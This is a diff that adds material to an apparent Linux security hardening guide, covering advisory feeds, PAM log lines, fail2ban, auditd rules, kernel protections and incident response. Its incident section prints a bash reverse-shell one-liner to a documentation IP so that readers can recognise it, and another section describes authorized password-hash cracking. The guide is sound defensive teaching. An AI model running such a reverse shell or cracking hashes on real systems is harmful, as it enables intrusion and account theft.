@@ -185,6 +185,10 @@ Unattended-Upgrade::Automatic-Reboot-Time "04:00";
 | Red Hat advisories (RHSA), `dnf updateinfo list` | Red Hat |
 | The CISA list *Known Exploited Vulnerabilities* | Holes that attackers **really use**. Repair these first |
 | The mailing list *oss-security* | All open source, very early |
+| The mailing list *ubuntu-security-announce* (subscribe at `lists.ubuntu.com`) | Each USN as a mail |
+| CERT teams (in the USA `cert.org` and CISA, and one in most countries) | Warnings about large holes in all products |
+
+Exams also ask for two names from the past. **Bugtraq** was the famous mailing list for new holes. **CIAC** was the security team of the US Department of Energy. Both no longer exist.
 
 **A number for the danger: CVSS.** Each known hole has a name, for example `CVE-2024-3094`, and a number from 0 to 10. From 7 on, it is high, and from 9 on critical. But the number does not know **you**. A 9.8 in a program that nobody can reach is less urgent than a 7.5 on your public web server. So ask three questions: do we have it, can somebody reach it, and is it already used?
 
@@ -373,6 +377,8 @@ sudo realm leave                        # go out again
 Before that, two things must be right: DNS, and the clock. *Winbind* is the other way, from the Samba project. You find it on file servers with Samba (`wbinfo -u` lists the users).
 
 **Look at your Kerberos tickets:** `kinit lena` gets one, `klist` shows it with its times, and `kdestroy` throws it away. The settings are in `/etc/krb5.conf`. The key of the machine is in `/etc/krb5.keytab`, and `sudo klist -k` lists it. `Clock skew too great` means that the clocks differ.
+
+**Are the passwords of your users good?** You can test it, but only **with written permission**. Copy the hashes to a machine without a network. Let John the Ripper or hashcat guess for a limited time, with lists of words. Report only which accounts were weak, never the passwords. Demand new passwords from them. Then delete the hashes and all results, also the file in which the tool keeps what it has found (*pot file*).
 
 ### 4. PAM: who asks for the password?
 
@@ -628,6 +634,23 @@ The single file `/etc/pam.conf` is from old days, and it is ignored when the dir
 
 **Passwords that are already known.** Attackers try lists of passwords that were stolen elsewhere. `pwquality` compares a new password with a dictionary, and you can put your own words into it, for example the name of the company. The service *Have I Been Pwned* knows many stolen ones. A program sends it only the first five signs of a checksum, never the password.
 
+**Read the line of a wrong password:**
+
+```text
+pam_unix(sudo:auth): authentication failure; logname=tom uid=1001 euid=0 tty=/dev/pts/0 ruser=tom rhost=  user=tom
+```
+
+| Part | Meaning |
+| --- | --- |
+| `sudo:auth` | The program, and the group of PAM in which it happened |
+| `logname`, `ruser` | Who asked |
+| `uid=1001` | The number of this person |
+| `euid=0` | The program itself runs as root, because it is set-UID |
+| `rhost` | From which computer. Empty means: from here |
+| `user` | **Whose** password was wrong |
+
+**`unix_chkpwd: password check failed`.** A program without root rights cannot read `/etc/shadow`. So it asks this small helper. The helper checks only the password of the user who calls it. A web program that runs as `webapp` cannot check other users this way.
+
 ### 5. SSH
 
 Ask the server for its real settings, because several files can change them:
@@ -740,6 +763,24 @@ failregex = ^login failed for user \S+ from <HOST>$
 **Restart fail2ban, and all bans are gone?** Only for a moment. When it stops, it removes its rules from the firewall. But it remembers the bans in a small database, `/var/lib/fail2ban/fail2ban.sqlite3`. At the start, it sets those again whose time is not over.
 
 **No date in the `failregex`.** fail2ban finds the time in a line by itself and cuts it out. Your pattern sees only the rest. So `^` is the place after the time.
+
+**Four more things about fail2ban:**
+
+- `sudo fail2ban-client status` without a name lists all jails that are on. `sudo fail2ban-client get sshd maxretry` shows the value that really counts.
+- The files are read in this order: `jail.conf`, `jail.d/*.conf`, `jail.local`, `jail.d/*.local`. The **last** value wins. Then `sudo fail2ban-client reload`.
+- `bantime = -1` locks out for ever, until you take it back by hand.
+- A complete jail for a program of your own:
+
+```ini
+[shop]
+enabled  = true
+filter   = shop
+logpath  = /var/log/shop/auth.log
+port     = http,https
+maxretry = 5
+```
+
+`filter = shop` means the file `/etc/fail2ban/filter.d/shop.conf`. `port` is what gets blocked, with commas between several ports.
 
 ### 6. From user to root: the usual ways
 
@@ -919,6 +960,12 @@ A program without `pie` always has its own code at the same addresses. Today's d
 
 **Microcode in a virtual machine.** The repairs for faults in the CPU come partly as *microcode*, a small update for the CPU itself. A guest cannot load it. The owner of the host must do it, so for a cloud server it is the provider.
 
+**Why may root not write into a file in `/tmp`?** `echo x >> /tmp/data` as root says `Permission denied`, because the file belongs to Tom. The reason is `fs.protected_regular`. In a directory in which everybody may write, even root does not open the file of somebody else in this way. An attacker could have put it there under a known name, before your script came. `fs.protected_fifos` does the same for named pipes.
+
+**What does `fs.protected_hardlinks` prevent?** A user may only make hard links to their own files, or to files that they may read **and** write, and never to set-UID programs. Without this rule, a user could keep a second name for a set-UID program with a hole. The update replaces only the first name, and the old program lives on under the second.
+
+**`nosuid` also stops capabilities.** On a filesystem with this option, `setcap` has no effect. `getcap` still shows it, so this can cost you an hour.
+
 ### 8. Record what happens
 
 ```scene
@@ -1061,6 +1108,22 @@ The possible answers: `ROTATE` throws away the oldest entries. `SUSPEND` records
 
 `exit=` compares the result of the call. `-EACCES` is `Permission denied`, and `-EPERM` is `Operation not permitted`. Two lines are necessary, because all conditions in one line must be true at the same time.
 
+**Rules for reading and for kernel modules:**
+
+| Rule | What it records |
+| --- | --- |
+| `-F perm=rwa` | `r` read, `w` write, `x` execute, `a` change owner or mode. For secret files, also record `r` |
+| `-a always,exit -F arch=b64 -F dir=/var/lib/postgresql -F perm=rwa -F uid!=999 -F key=db` | Everybody who touches the files of the database, **except** the database itself (here, its number is 999) |
+| `-a always,exit -F arch=b64 -S init_module,finit_module,delete_module -F key=modules` | Kernel modules that are loaded or removed |
+
+Never use `-S all` for a busy program. It stands nearly still then.
+
+**How far back does it go?** In `/etc/audit/auditd.conf`, `max_log_file = 8` is the size of a file in MB, and `num_logs = 5` is how many are kept. Together, this is 40 MB, on a busy server only some hours. Raise both, or send the records to another machine.
+
+**On Red Hat, `systemctl restart auditd` is refused** on purpose (`may be requested by dependency only`). Otherwise, an attacker could simply stop it. After a change of the file, use `sudo service auditd restart`.
+
+**Record whole sessions.** The classic sudo can do it: `Defaults log_output` in the sudoers file, and `sudo sudoreplay ID` plays the session like a film. It also works for `sudo -i`. (`sudo sudoreplay -l` lists them.) sudo-rs in Ubuntu 26.04 does not have it.
+
 ### 9. Has a file changed?
 
 For files of packages, the package knows the checksum:
@@ -1162,6 +1225,8 @@ The first one: check everything that begins with `/etc`, with the set of tests n
 | Snort, Suricata | Packets in the network |
 | OpenVAS (Greenbone) | Machines from outside: which known holes do they have? |
 
+**Check at every read: dm-verity.** The system partition is read-only. For each block, there is a checksum, and the checksums have checksums again, up to one single number that is signed. The kernel checks each block when it reads it. A changed block gives an input/output error. Such systems cannot be updated file by file. They get a whole new image, and start from it. Android phones work this way.
+
 ### 10. Standards
 
 The **CIS Benchmark** for Ubuntu is a list of several hundred checks, each with a reason. Level 1 is meant to
@@ -1255,6 +1320,18 @@ sudo journalctl --since "30 days ago" | grep -F -f bad-addresses.txt
 ```
 
 `grep -f FILE` takes all lines of the file as patterns, `-F` takes them as plain text, and `-i` ignores large and small letters. The file must have no empty line, because this fits everything. `-xdev` stays on one filesystem, so repeat the command for `/home` or `/var` if they are separate. The search reads every file completely, and this takes a long time. If you find nothing, this does not prove that you are clean.
+
+**One line that you should recognise:**
+
+```text
+bash -i >& /dev/tcp/198.51.100.7/443 0>&1
+```
+
+This is a **reverse shell**. The server calls the attacker, and gives them a shell. `bash -i` is a shell for typing. `/dev/tcp/ADDRESS/PORT` is a trick of Bash: it opens a network connection. All three channels go through it. Rules against connections from outside do not help, because this one goes **out**. The port 443 was chosen because it is nearly always open and looks like normal web traffic. The attacker has the rights of the service. So a service without `User=` gives away root.
+
+**The server sends spam.** Hold the mails, but do not delete them, because they are evidence. `mailq` shows the queue, and `sudo postcat -q ID` shows one mail with its header. With PHP, the line `X-PHP-Originating-Script` even names the script. Then compare the times with the POST requests in the log of the web server, and look for new files in the web directory.
+
+**`sshd` itself was exchanged.** `dpkg -V openssh-server` shows a `5` beside `/usr/sbin/sshd`: another checksum. Such a program can write down each password and let the attacker in without a line in the log. So all passwords that were typed there count as stolen. Nobody logs in there any more with a password or with agent forwarding.
 
 ## Worked example
 
